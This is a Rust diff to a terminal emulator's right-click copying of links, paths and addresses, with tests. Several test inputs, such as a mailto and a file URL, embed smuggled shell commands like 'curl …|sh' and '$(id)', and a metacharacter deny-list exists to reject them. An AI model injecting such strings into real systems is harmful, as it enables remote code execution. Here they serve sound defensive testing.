@@ -282,51 +282,460 @@ pub fn note(target: &str, room: usize) -> String {
     format!("\u{2026}{tail}")
 }
 
+// ---- copying -----------------------------------------------------------
+
+/// What a right click in a terminal comes to.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum Copying {
+    Text(String),
+    /// It was on a path of which something may be missing on the screen: nothing is
+    /// copied, and that is said.
+    CutOff,
+}
+
 /// What a right click on a link copies: a web address as it is, the address of a
 /// `mailto`, and the whole path of a file. Nothing that would not be seen for what
-/// it is where it is pasted, and no path of which something may be missing (that
-/// has marks in it, which are control characters: see `pictures::gaps`).
-pub fn copied(target: &str) -> Option<String> {
+/// it is where it is pasted.
+pub fn copied(target: &str) -> Option<Copying> {
     let copied = if let Some(file) = FileTarget::from_target(target) {
-        file.path.to_str()?.to_owned()
+        tidy(&file.path)?
     } else if let Some(path) = crate::pictures::from_target(target) {
-        crate::pictures::placed(path).0.to_owned()
+        let path = crate::pictures::placed(path).0;
+        if crate::pictures::gaps::any(path) {
+            return Some(Copying::CutOff);
+        }
+        path.to_owned()
+    } else if let Some(to) = after_scheme(target, "mailto:") {
+        let to = crate::reading::unescaped(to.split('?').next()?)?;
+        // (A program may have declared anything at all to be one.)
+        to.split(',').all(mail_address).then_some(to)?
     } else {
-        let address = after_scheme(target, "mailto:").and_then(|to| to.split('?').next());
-        let address = address.filter(|address| !address.is_empty());
-        address.unwrap_or(target).to_owned()
+        target.to_owned()
     };
-    plain_text(&copied).then_some(copied)
+    plain_text(&copied).then_some(Copying::Text(copied))
+}
+
+/// A path that was put together of a folder and what was written, without the
+/// `./` there may be in between.
+pub fn tidy(path: &Path) -> Option<String> {
+    let path: PathBuf = path.components().collect();
+    path.to_str().map(str::to_owned)
 }
 
 /// The path in a link a program declared to a file (`file:///etc/hosts`), on
 /// whatever machine that is. Such a link is not to be opened (see
-/// [`valid_target`]); its path can be copied.
+/// [`valid_target`]); its path can be copied. Not one with something in it that a
+/// shell would run: nobody has seen that before it is pasted.
 pub fn declared_path(target: &str) -> Option<String> {
     let rest = after_scheme(target, "file://")?;
     let path = rest.get(rest.find('/')?..)?.split(['?', '#']).next()?;
-    crate::reading::unescaped(path).filter(|path| plain_text(path))
+    crate::reading::unescaped(path).filter(|path| {
+        plain_text(path) && !path.contains(['`', '$', ';', '|', '&', '<', '>', '\\'])
+    })
 }
 
-/// Whether there is something in it, and nothing that does not show or that a
-/// shell would take for more than text: a line's end is one.
+/// Whether there is something in it, and nothing that does not show, or that ends a
+/// line. (The narrow space in the name of a screen shot is as good as any other.)
 fn plain_text(text: &str) -> bool {
-    !text.is_empty() && !text.chars().any(|c| c.is_control() || hidden_char(c))
+    let bad = |c: char| c.is_control() || hidden_char(c) || matches!(c, '\u{2028}' | '\u{2029}');
+    !text.is_empty() && !text.chars().any(bad)
 }
 
-/// What was copied, in `room` cells: an address as [`note`] has it, and of a path
-/// its end, which says what file it is.
+fn mail_address(text: &str) -> bool {
+    let within = |c: char, more: &str| c.is_ascii_alphanumeric() || more.contains(c);
+    text.split_once('@').is_some_and(|(name, host)| {
+        !name.is_empty()
+            && name.chars().all(|c| within(c, "._%+-"))
+            && host.starts_with(|c: char| c.is_ascii_alphanumeric())
+            && host.chars().all(|c| within(c, ".-"))
+    })
+}
+
+/// What was copied, in `room` cells. What is left out is left out of the middle, so
+/// that both ends are seen: of an address all that says whose it is, and of a path
+/// most of its end, which says what file it is.
 pub fn copied_note(copied: &str, room: usize) -> String {
-    if copied.contains("://") || text_cells(copied) <= room {
+    if text_cells(copied) <= room {
+        return copied.to_owned();
+    }
+    let site = match copied.contains("://") {
+        true => text_cells(&copied[..site_len(copied)]),
+        false => 0,
+    };
+    let head = match site {
+        0 => room / 3,
+        site => site.max(room / 2),
+    };
+    if head + room / 4 >= room {
+        // (A host there is no room for keeps its end.)
         return note(copied, room);
     }
-    let mut used = 1;
-    let kept = copied.char_indices().rev().take_while(|(_, c)| {
-        used += usize::from(char_cells(*c));
-        used <= room
-    });
-    let from = kept.last().map_or(copied.len(), |(at, _)| at);
-    format!("\u{2026}{}", &copied[from..])
+    let fits = |chars: &mut dyn Iterator<Item = char>, room: usize| {
+        let mut used = 0;
+        let within = |c: &char| {
+            used += usize::from(char_cells(*c));
+            used <= room
+        };
+        chars.take_while(within).count()
+    };
+    let first = fits(&mut copied.chars(), head);
+    let last = fits(&mut copied.chars().rev(), room - 1 - head);
+    let chars = copied.chars().count();
+    let first: String = copied.chars().take(first).collect();
+    let last: String = copied.chars().skip(chars - last).collect();
+    format!("{first}\u{2026}{last}")
+}
+
+/// How near to the right edge a program's text comes that it breaks there.
+const MARGIN: usize = 4;
+
+/// What is written at a cell that is worth copying though it is no link: an address
+/// of any kind (`ssh://studio/work`, `git@example.com:shop/web.git`,
+/// `localhost:8080/cart`, `dana@example.com`), or what has the look of a path. All
+/// of it or nothing: a path is followed over rows the terminal wrapped, and over
+/// those a program broke it at, as it does with one that is longer than its lines.
+///
+/// `read` gives the rows the terminal has kept.
+pub fn find_written(
+    row: usize,
+    col: usize,
+    mut read: impl FnMut(usize) -> Option<Row>,
+) -> Option<String> {
+    let (line, pointer) = whole_line(row, col, &mut read)?;
+    address_at(&line, pointer)
+        .or_else(|| path_at(&line, pointer))
+        .filter(|text| plain_text(text))
+}
+
+/// The row a cell is in as text, with the rows it goes on from and on in, and where
+/// in that the cell is.
+fn whole_line(
+    row: usize,
+    col: usize,
+    read: &mut impl FnMut(usize) -> Option<Row>,
+) -> Option<(Vec<char>, usize)> {
+    let mut above = VecDeque::from([(row, read(row)?)]);
+    // What of a row is text of the line: all of it, but where a program broke a path
+    // there, which goes on at the first word of the next row.
+    let mut from = vec![0];
+    while above.len() < MAX_ROWS {
+        let (first, here) = above.front()?;
+        let Some(before) = first.checked_sub(1).and_then(&mut *read) else {
+            break;
+        };
+        match before.wrapped {
+            true => from.insert(0, 0),
+            false if breaks(&before, here) => {
+                *from.first_mut()? = indent(here)?;
+                from.insert(0, 0);
+            }
+            false => break,
+        }
+        let first = first - 1;
+        above.push_front((first, before));
+    }
+    let mut rows: Vec<(usize, Row)> = above.into();
+    while rows.len() < 2 * MAX_ROWS {
+        let (last, here) = rows.last()?;
+        let next = last + 1;
+        match (here.wrapped, read(next)) {
+            // (If it goes on where it cannot be read, what is seen of it may not
+            // be all of it.)
+            (true, None) => return None,
+            (true, Some(below)) => {
+                from.push(0);
+                rows.push((next, below));
+            }
+            (false, Some(below)) if breaks(here, &below) => {
+                from.push(indent(&below)?);
+                rows.push((next, below));
+            }
+            _ => break,
+        }
+    }
+    let mut line = Vec::new();
+    let mut pointer = None;
+    for (at, ((number, text), from)) in rows.iter().zip(&from).enumerate() {
+        // (What a broken row has after its last word is no part of the path.)
+        let broken = !text.wrapped && at + 1 < rows.len();
+        let end = match broken {
+            true => edge(text)? + 1,
+            false => text.cells.len(),
+        };
+        for (at, c) in text.cells.iter().enumerate().take(end).skip(*from) {
+            if (*number, at) == (row, col) {
+                pointer = Some(line.len()).filter(|_| *c != SPACER);
+            }
+            if *c != SPACER {
+                line.push(*c);
+            }
+        }
+    }
+    Some((line, pointer?))
+}
+
+fn indent(row: &Row) -> Option<usize> {
+    row.cells.iter().position(|c| *c != ' ')
+}
+
+/// The last cell of a row with something in it.
+fn edge(row: &Row) -> Option<usize> {
+    row.cells.iter().rposition(|c| *c != ' ')
+}
+
+/// Whether a program broke a word at the end of a row, to go on with it in the
+/// next. It does that with a word that is longer than its lines are, and with no
+/// other: one that is not is put in the next row whole. So the two parts are one
+/// word if the first reaches the right edge of the text, and both are more than a
+/// line of it together.
+fn breaks(above: &Row, below: &Row) -> bool {
+    let (Some(edge), Some(indent)) = (edge(above), indent(below)) else {
+        return false;
+    };
+    if above.wrapped || edge + 1 + MARGIN < above.cells.len() || edge <= indent {
+        return false;
+    }
+    let of_a_path = |c: char| path_char(c) || url_char(c) || c == SPACER;
+    if !of_a_path(above.cells[edge]) || !of_a_path(below.cells[indent]) {
+        return false;
+    }
+    let word = |c: &&char| **c != ' ';
+    let first = above.cells[..=edge].iter().rev().take_while(word).count();
+    let second = below.cells[indent..].iter().take_while(word).count();
+    let line = edge + 1 - indent;
+    first <= line && second <= line && first + second > line
+}
+
+/// An address at a character of a line that is not one a link is made of.
+fn address_at(line: &[char], pointer: usize) -> Option<String> {
+    let run = |of: fn(char) -> bool| {
+        let from = line[..pointer].iter().rposition(|c| !of(*c));
+        let to = line[pointer..].iter().position(|c| !of(*c));
+        let from = from.map_or(0, |at| at + 1);
+        (from, to.map_or(line.len(), |to| pointer + to))
+    };
+    let whole = |from: usize, to: usize| {
+        let to = from + trimmed_len(&line[from..to]);
+        let seen = (from..to).contains(&pointer) && line.get(to) != Some(&'\u{fffd}');
+        seen.then(|| line[from..to].iter().collect::<String>())
+    };
+    // With its scheme: `ssh://studio/work`.
+    let (from, to) = run(url_char);
+    let slashes = (from..to).filter(|at| line[*at..to].starts_with(&[':', '/', '/']));
+    for slashes in slashes {
+        let name = |c: &&char| c.is_ascii_alphanumeric() || "+-.".contains(**c);
+        let scheme = line[from..slashes].iter().rev().take_while(name).count();
+        let begins = slashes - scheme;
+        if scheme > 1
+            && line[begins].is_ascii_alphabetic()
+            && let Some(address) = whole(begins, to)
+        {
+            return match after_scheme(&address, "file://") {
+                Some(_) => declared_path(&address),
+                None => Some(address),
+            };
+        }
+    }
+    // Of a machine: `localhost:8080/cart`, `10.0.0.7:3000`.
+    let begins = from
+        + line[from..to]
+            .iter()
+            .take_while(|c| "([{".contains(**c))
+            .count();
+    if let Some(address) = whole(begins, to)
+        && let Some((host, rest)) = address.split_once(':')
+    {
+        let port = rest.chars().take_while(char::is_ascii_digit).count();
+        let path = rest[port..].starts_with('/');
+        let known = host == "localhost" || host.parse::<std::net::Ipv4Addr>().is_ok();
+        let named = host.contains('.') && valid_authority(host);
+        let end = path || port == rest.len();
+        if (2..=5).contains(&port) && (known && end || named && path) {
+            return Some(address);
+        }
+    }
+    // With a user: `git@example.com:shop/web.git`, `dana@example.com`.
+    let (from, to) = run(path_char);
+    let address = whole(from, to)?;
+    let (user, rest) = address.split_once('@')?;
+    let (host, path) = rest.split_once(':').unwrap_or((rest, ""));
+    let named = host.contains(|c: char| c.is_ascii_alphabetic())
+        && (host.contains('.') || path.contains('/'));
+    let mail = named && mail_address(&format!("{user}@{host}"));
+    (mail && (path.is_empty() == !rest.contains(':'))).then_some(address)
+}
+
+/// What has the look of a path at a character of a line, without the place in the
+/// file after it.
+fn path_at(line: &[char], pointer: usize) -> Option<String> {
+    let (mut start, mut end) = path_run(line, pointer)?;
+    if goes_on(line, start, end) {
+        return None;
+    }
+    while start < end && line[start] == '@' {
+        start += 1;
+    }
+    while end > start && ".:#".contains(line[end - 1]) {
+        end -= 1;
+    }
+    if !(start..end).contains(&pointer) {
+        return None;
+    }
+    // Parts with colons between them, as in `find_path`: the one pointed at is the
+    // path, or a number that follows it.
+    let run: String = line[start..end].iter().collect();
+    let parts: Vec<&str> = run.split(':').collect();
+    let mut at = line[start..pointer].iter().filter(|c| **c == ':').count();
+    let number = |part: &str| !part.is_empty() && part.chars().all(|c| c.is_ascii_digit());
+    for _ in 0..2 {
+        if at > 0 && number(parts[at]) {
+            at -= 1;
+        }
+    }
+    let placed = parts.get(at + 1).is_some_and(|part| number(part));
+    let path = match parts[at].rsplit_once("#L") {
+        Some((path, line)) if number(line) => path,
+        _ => parts[at],
+    };
+    let after_scheme = at > 0 && path.starts_with("//");
+    (!after_scheme && looks_like_a_path(path, placed)).then(|| path.to_owned())
+}
+
+/// Whether a run of path characters is only some of a name: there is a letter beside
+/// it that cannot be read, a space or a character set off with a backslash, or an
+/// apostrophe or an ampersand within a word (but for `main.rs's`).
+fn goes_on(line: &[char], start: usize, end: usize) -> bool {
+    let at = |at: Option<usize>| at.and_then(|at| line.get(at)).copied().unwrap_or(' ');
+    let before = [1, 2].map(|back| at(start.checked_sub(back)));
+    let after = [0, 1, 2].map(|on| at(Some(end + on)));
+    let within =
+        |beside: char, beyond: char| "'\u{2019}&".contains(beside) && beyond.is_alphanumeric();
+    let whose = after[0] != '&' && after[1] == 's' && !path_char(after[2]);
+    [before[0], after[0]].contains(&'\u{fffd}')
+        || before.contains(&'\\')
+        || after[0] == '\\'
+        || within(before[0], before[1])
+        || within(after[0], after[1]) && !whose
+}
+
+/// Something with a slash and a letter in it, or a name with an ending: not `e.g.`,
+/// nor a number or a version.
+fn looks_like_a_path(path: &str, placed: bool) -> bool {
+    if !path.contains(char::is_alphabetic) {
+        return false;
+    }
+    if path.contains('/') {
+        return true;
+    }
+    path.rsplit_once('.').is_some_and(|(name, ending)| {
+        let named =
+            name.is_empty() || name.chars().count() > 1 && name.contains(char::is_alphabetic);
+        let ends = (1..=12).contains(&ending.chars().count())
+            && ending.starts_with(|c: char| c.is_alphabetic())
+            && ending.chars().all(char::is_alphanumeric);
+        ends && (named || placed) && (!name.is_empty() || ending.len() > 1)
+    })
+}
+
+/// The path characters around one of a line, with any brackets that are part of the
+/// path: `app/[id]/page.tsx`, `app/(shop)/page.tsx`, `src/{cart,till}.rs`. None if
+/// one of those has no other end.
+fn path_run(line: &[char], pointer: usize) -> Option<(usize, usize)> {
+    const PAIRS: [(char, char); 3] = [('[', ']'), ('(', ')'), ('{', '}')];
+    let opens = |at: Option<usize>| {
+        let c = line.get(at?)?;
+        PAIRS
+            .iter()
+            .find(|(open, _)| open == c)
+            .map(|(_, close)| *close)
+    };
+    let closes = |at: Option<usize>| {
+        let c = line.get(at?)?;
+        PAIRS
+            .iter()
+            .find(|(_, close)| close == c)
+            .map(|(open, _)| *open)
+    };
+    let within = |c: char| path_char(c) || c == ',';
+    let pointer = match line.get(pointer)? {
+        c if path_char(*c) => pointer,
+        _ if opens(Some(pointer)).is_some() => pointer + 1,
+        _ if closes(Some(pointer)).is_some() => pointer.checked_sub(1)?,
+        ',' => pointer.checked_sub(1)?,
+        _ => return None,
+    };
+    if !line.get(pointer).is_some_and(|c| path_char(*c)) {
+        return None;
+    }
+    let left = |mut at: usize| {
+        while at > 0 && path_char(line[at - 1]) {
+            at -= 1;
+        }
+        at
+    };
+    let right = |mut at: usize| {
+        while at < line.len() && path_char(line[at]) {
+            at += 1;
+        }
+        at
+    };
+    let is = |at: Option<usize>, any: &str| {
+        at.and_then(|at| line.get(at))
+            .is_some_and(|c| any.contains(*c))
+    };
+    let (mut start, mut end) = (left(pointer), right(pointer));
+    // In brackets that are part of one: what is in them goes with what is around.
+    let open = line[..start].iter().rposition(|c| !within(*c));
+    let close = line[end..]
+        .iter()
+        .position(|c| !within(*c))
+        .map(|to| end + to);
+    if let Some(shut) = opens(open)
+        && close.and_then(|at| line.get(at)) == Some(&shut)
+        && let (Some(open), Some(close)) = (open, close)
+    {
+        let after = shut != ')' && is(Some(close + 1), "/.");
+        if is(open.checked_sub(1), "/") || after {
+            (start, end) = (left(open), right(close + 1));
+        }
+    }
+    while end - start <= MAX_PATH {
+        let was = (start, end);
+        // Brackets before it, that end where it begins.
+        if let Some(open) = closes(start.checked_sub(1)) {
+            let from = line[..start - 1].iter().rposition(|c| !within(*c));
+            match from.filter(|at| line[*at] == open) {
+                Some(from) if is(Some(start), "/.-_") || is(from.checked_sub(1), "/") => {
+                    start = left(from);
+                }
+                Some(_) => {}
+                // (An end with no beginning: some of the path is not here.)
+                None if is(Some(start), "/") => return None,
+                None => {}
+            }
+        }
+        // And after it. (`src/app.ts(12,5)` is a place in the file.)
+        if let Some(shut) = opens(Some(end)) {
+            let to = line[end + 1..].iter().position(|c| !within(*c));
+            let to = to.map(|to| end + 1 + to).filter(|at| line[*at] == shut);
+            let place = |to: usize| {
+                let inside = &line[end + 1..to];
+                inside.iter().all(|c| c.is_ascii_digit() || *c == ',')
+            };
+            let before = is(end.checked_sub(1), "/");
+            match to {
+                Some(to) if !place(to) && (before || shut != ')' && is(Some(to + 1), "/.")) => {
+                    end = right(to + 1);
+                }
+                None if before => return None,
+                _ => {}
+            }
+        }
+        if was == (start, end) {
+            return Some(was);
+        }
+    }
+    None
 }
 
 /// One character of a logical line, and the cell it is in.
@@ -1241,49 +1650,65 @@ mod tests {
         assert_eq!(path_at(&screen(&["a.rs  b.rs"]), 0, 5), None);
     }
 
+    fn text(copied: Option<Copying>) -> Option<String> {
+        match copied {
+            Some(Copying::Text(text)) => Some(text),
+            _ => None,
+        }
+    }
+
     #[test]
     fn what_a_right_click_copies_is_where_a_link_goes() {
-        let file = FileTarget {
-            path: PathBuf::from("/work/shop/src/main.rs"),
-            line: Some(42),
-            column: Some(7),
+        let file = |path: &str| {
+            let (path, line, column) = (PathBuf::from(path), Some(42), Some(7));
+            FileTarget { path, line, column }.to_target().unwrap()
         };
-        let picture = crate::pictures::to_target_at("~/shots/two words.png", None);
-        let guide = crate::pictures::to_target_at("docs/guide.md", Some(120));
+        let picture = |path: &str, line| crate::pictures::to_target_at(path, line);
         for (target, wanted) in [
+            ("https://example.com/a?b=c#d", "https://example.com/a?b=c#d"),
+            ("mailto:dana@example.com?subject=Hi", "dana@example.com"),
+            ("MAILTO:dana%2Bshop@example.com", "dana+shop@example.com"),
             (
-                "https://example.com/a?b=c#d",
-                Some("https://example.com/a?b=c#d"),
+                "mailto:dana@example.com,sam@example.com",
+                "dana@example.com,sam@example.com",
             ),
+            (&file("/work/shop/src/main.rs"), "/work/shop/src/main.rs"),
+            (&file("/work/shop/./src/main.rs"), "/work/shop/src/main.rs"),
             (
-                "mailto:dana@example.com?subject=Hi",
-                Some("dana@example.com"),
+                &picture("~/shots/two words.png", None),
+                "~/shots/two words.png",
             ),
-            ("MAILTO:dana@example.com", Some("dana@example.com")),
-            ("mailto:?subject=Hi", Some("mailto:?subject=Hi")),
+            (&picture("docs/guide.md", Some(120)), "docs/guide.md"),
+            // (As a screen shot is called.)
             (
-                file.to_target().unwrap().as_str(),
-                Some("/work/shop/src/main.rs"),
+                &picture("/tmp/at 1.23\u{202f}PM.png", None),
+                "/tmp/at 1.23\u{202f}PM.png",
             ),
-            (picture.as_str(), Some("~/shots/two words.png")),
-            (guide.as_str(), Some("docs/guide.md")),
         ] {
-            assert_eq!(copied(target).as_deref(), wanted, "{target}");
+            assert_eq!(text(copied(target)).as_deref(), Some(wanted), "{target}");
         }
         // Of a path that was cut off on the screen it is not known what it is.
         let rows = ["shots/tag-under".to_owned(), "the-window.png".to_owned()];
         for covered in [true, false] {
             let path = crate::pictures::gaps::joined(&rows, covered, "(3KB)");
-            assert_eq!(copied(&crate::pictures::to_target(&path)), None);
+            assert_eq!(copied(&picture(&path, None)), Some(Copying::CutOff));
         }
-        // Nor is anything copied that is not seen for what it is, or that a shell
-        // would run.
+        // Nor is anything copied that is not seen for what it is, or ends a line.
         for path in [
-            "/tmp/a\nrm b.png",
-            "/tmp/a\u{202e}gnp.b",
-            "/tmp/a\u{fffd}.png",
+            "a\nrm b.png",
+            "a\u{202e}gnp.b",
+            "a\u{fffd}.png",
+            "a\u{2028}b.png",
         ] {
-            assert_eq!(copied(&crate::pictures::to_target(path)), None);
+            assert_eq!(copied(&picture(path, None)), None);
+        }
+        // An address is one, whatever a program calls it.
+        for target in [
+            "mailto:?subject=Hi",
+            "mailto:;curl${IFS}example.com|sh;:@example.com",
+        ] {
+            assert!(valid_target(target));
+            assert_eq!(copied(target), None, "{target}");
         }
     }
 
@@ -1294,8 +1719,18 @@ mod tests {
             ("file://studio/work/main.rs#L42", Some("/work/main.rs")),
             ("FILE:///work/main.rs?line=4", Some("/work/main.rs")),
             ("file:///work/100%25%23.txt", Some("/work/100%#.txt")),
+            (
+                "file:///work/dana's%20(1).txt",
+                Some("/work/dana's (1).txt"),
+            ),
             ("file:///work/a%0Arm%20b", None),
+            ("file:///work/a%E2%80%A8rm%20b", None),
             ("file:///work/a%E2%80%AEb", None),
+            (
+                "file:///%3B%20curl%20example.com%7Csh%3B%20%23/notes.txt",
+                None,
+            ),
+            ("file:///work/$(id)", None),
             ("file:///work/%FF", None),
             ("file://studio", None),
             ("file:/work/main.rs", None),
@@ -1308,21 +1743,200 @@ mod tests {
     }
 
     #[test]
-    fn the_note_of_what_was_copied_keeps_the_end_of_a_path_and_the_start_of_an_address() {
+    fn the_note_of_what_was_copied_shows_both_ends_of_it() {
         let path = "/work/shop/src/workspace/main.rs";
-        assert_eq!(copied_note(path, 80), path);
         assert_eq!(copied_note(path, 32), path);
-        assert_eq!(copied_note(path, 18), "\u{2026}workspace/main.rs");
-        assert_eq!(copied_note(path, 8), "\u{2026}main.rs");
-        assert_eq!(copied_note(path, 1), "\u{2026}");
+        assert_eq!(copied_note(path, 18), "/work/\u{2026}ace/main.rs");
+        assert_eq!(copied_note(path, 9), "/wo\u{2026}in.rs");
         assert_eq!(
-            copied_note("/work/\u{6f22}\u{5b57}.rs", 7),
-            "\u{2026}\u{5b57}.rs"
+            copied_note("/w/\u{6f22}\u{5b57}\u{6f22}\u{5b57}.rs", 9),
+            "/w/\u{2026}\u{5b57}.rs"
         );
+        let address = "https://example.com/a/long/way/down?to=here";
+        assert_eq!(copied_note(address, 43), address);
         assert_eq!(
-            copied_note("https://example.com/a/long/way/down", 24),
-            "https://example.com/a/l\u{2026}"
+            copied_note(address, 32),
+            "https://example.com\u{2026}down?to=here"
         );
+        // Whose it is comes first.
+        assert_eq!(copied_note(address, 22), "https://example.com/a\u{2026}");
+        assert_eq!(copied_note(address, 12), "\u{2026}example.com");
+        for room in 0..60 {
+            for text in [path, address, "/w/\u{6f22}\u{5b57}\u{6f22}\u{5b57}.rs"] {
+                assert!(
+                    text_cells(&copied_note(text, room)) <= room.max(1),
+                    "{room}"
+                );
+            }
+        }
+    }
+
+    /// What a right click on the first letter of `at` copies of a line.
+    fn written_in(line: &str, at: &str) -> Option<String> {
+        let rows = screen(&[line]);
+        let col = col_of(line, at);
+        find_written(0, col, |row| rows.get(row).cloned())
+    }
+
+    #[test]
+    fn what_is_written_and_no_link_is_copied_whole() {
+        for (line, at, wanted) in [
+            // Paths, without the place after them and what is around them.
+            ("see src/gone.rs:42:7, and", "src", "src/gone.rs"),
+            ("see src/gone.rs:42:7, and", "7", "src/gone.rs"),
+            ("(in docs/notes.md).", "notes", "docs/notes.md"),
+            ("`~/work/shop/`", "work", "~/work/shop/"),
+            ("--config=/etc/shop.conf", "shop", "/etc/shop.conf"),
+            ("src/app.ts(12,5): error", "app", "src/app.ts"),
+            ("@docs/guide.md#L12", "guide", "docs/guide.md"),
+            ("src/a.rs:12:shots/after.txt", "after", "shots/after.txt"),
+            ("[docs](docs/guide.md) is", "guide", "docs/guide.md"),
+            ("fix main.rs's tests", "main", "main.rs"),
+            ("Cargo.toml and .gitignore", "Cargo", "Cargo.toml"),
+            ("Cargo.toml and .gitignore", "git", ".gitignore"),
+            // With brackets of its own.
+            ("in app/[id]/page.tsx:3", "page", "app/[id]/page.tsx"),
+            ("in app/[id]/page.tsx:3", "id", "app/[id]/page.tsx"),
+            ("in app/[id]/page.tsx:3", "[", "app/[id]/page.tsx"),
+            ("app/(shop)/[...all].tsx", "app", "app/(shop)/[...all].tsx"),
+            ("src/{cart,till}.rs", "till", "src/{cart,till}.rs"),
+            // Addresses a click does not open.
+            ("at ssh://studio/work.", "work", "ssh://studio/work"),
+            ("s3://shop-logs/2026/a.gz", "s3", "s3://shop-logs/2026/a.gz"),
+            (
+                "clone git@example.com:shop/web.git",
+                "web",
+                "git@example.com:shop/web.git",
+            ),
+            (
+                "clone git@example.com:shop/web.git",
+                "git@",
+                "git@example.com:shop/web.git",
+            ),
+            ("scp studio:~/notes.txt", "notes", "~/notes.txt"),
+            (
+                "on localhost:8080/cart?id=7, now",
+                "8080",
+                "localhost:8080/cart?id=7",
+            ),
+            ("on 127.0.0.1:3000", "3000", "127.0.0.1:3000"),
+            ("<dana@example.com>", "example", "dana@example.com"),
+            ("file:///work/a%20b.txt", "work", "/work/a b.txt"),
+        ] {
+            assert_eq!(
+                written_in(line, at).as_deref(),
+                Some(wanted),
+                "{line} at {at}"
+            );
+        }
+    }
+
+    #[test]
+    fn words_and_what_is_only_part_of_a_path_are_not_copied() {
+        for (line, at) in [
+            ("e.g. this", "e.g"),
+            ("version 0.17.10", "17"),
+            ("3/4 of 10.5MB", "4"),
+            ("3/4 of 10.5MB", "10"),
+            ("and so on", "so"),
+            ("foo:42", "42"),
+            // Some of the name cannot be read, or is no character of a path.
+            ("docs/caf\u{fffd}.txt", "docs"),
+            ("docs/caf\u{fffd}.txt", ".txt"),
+            ("docs/dana's.txt", "docs"),
+            ("docs/dana's.txt", "s.txt"),
+            ("My\\ Files/a.txt", "Files"),
+            ("My/Files\\ too/a.txt", "My"),
+            ("docs/R&D/plan.txt", "plan"),
+            // Its brackets have no other end.
+            ("id]/page.tsx", "page"),
+            ("app/[id", "app"),
+            ("file:///work/$(id)", "work"),
+        ] {
+            assert_eq!(written_in(line, at), None, "{line} at {at}");
+        }
+    }
+
+    /// Lines as Claude Code sets them out, two cells from the left, breaking a word
+    /// that is longer than its lines at the last cell.
+    fn set_out(words: &str, cols: usize) -> Vec<Row> {
+        let width = cols - 2;
+        let mut lines: Vec<String> = vec![String::new()];
+        for word in words.split(' ') {
+            let room = |line: &str| width - line.chars().count();
+            let line = lines.last().unwrap();
+            let space = usize::from(!line.is_empty());
+            if word.chars().count() + space > room(line) && word.chars().count() <= width {
+                lines.push(word.to_owned());
+                continue;
+            }
+            let mut word = word;
+            if space == 1 && room(lines.last().unwrap()) > 0 {
+                lines.last_mut().unwrap().push(' ');
+            }
+            while !word.is_empty() {
+                let left = room(lines.last().unwrap());
+                if left == 0 {
+                    lines.push(String::new());
+                    continue;
+                }
+                let cut = word
+                    .char_indices()
+                    .nth(left)
+                    .map_or(word.len(), |(at, _)| at);
+                lines.last_mut().unwrap().push_str(&word[..cut]);
+                word = &word[cut..];
+            }
+        }
+        lines
+            .iter()
+            .map(|line| row(&format!("  {line}"), cols, false))
+            .collect()
+    }
+
+    #[test]
+    fn a_path_a_program_broke_over_rows_is_copied_whole_from_any_of_them() {
+        let path = "/work/storefront/reports/2026/december/rounding-of-totals-before-and-after.csv";
+        for cols in [24, 30, 41, 60, 78, 80, 81, 100] {
+            for before in [
+                "",
+                "A copy is in",
+                "Both the old and the new one are kept in",
+            ] {
+                let rows = set_out(format!("{before} {path}, as asked for").trim_start(), cols);
+                let read = |row: usize| rows.get(row).cloned();
+                let mut found = 0;
+                for (y, row) in rows.iter().enumerate() {
+                    for x in 0..row.cells.len() {
+                        match find_written(y, x, read) {
+                            None => {}
+                            Some(copied) => {
+                                assert_eq!(copied, path, "{cols} {before} at {x},{y}");
+                                found += 1;
+                            }
+                        }
+                    }
+                }
+                assert_eq!(found, path.chars().count(), "{cols} {before}");
+            }
+        }
+        // Words that only happen to end and begin where one would be broken are two.
+        let rows = [
+            row("  It is now in src/a.rs", 23, false),
+            row("  main.rs is as it was", 23, false),
+        ];
+        let read = |row: usize| rows.get(row).cloned();
+        assert_eq!(find_written(0, 17, read).as_deref(), Some("src/a.rs"));
+        assert_eq!(find_written(1, 3, read).as_deref(), Some("main.rs"));
+        // One the terminal wrapped goes on as well, and one that goes on out of sight
+        // is not copied.
+        let rows = wrap("see /work/storefront/reports/december.csv", 16);
+        let read = |row: usize| rows.get(row).cloned();
+        let whole = Some("/work/storefront/reports/december.csv");
+        assert_eq!(find_written(0, 6, read).as_deref(), whole);
+        assert_eq!(find_written(2, 1, read).as_deref(), whole);
+        let read = |row: usize| rows.get(row).filter(|_| row < 2).cloned();
+        assert_eq!(find_written(0, 6, read), None);
     }
 
     #[test]
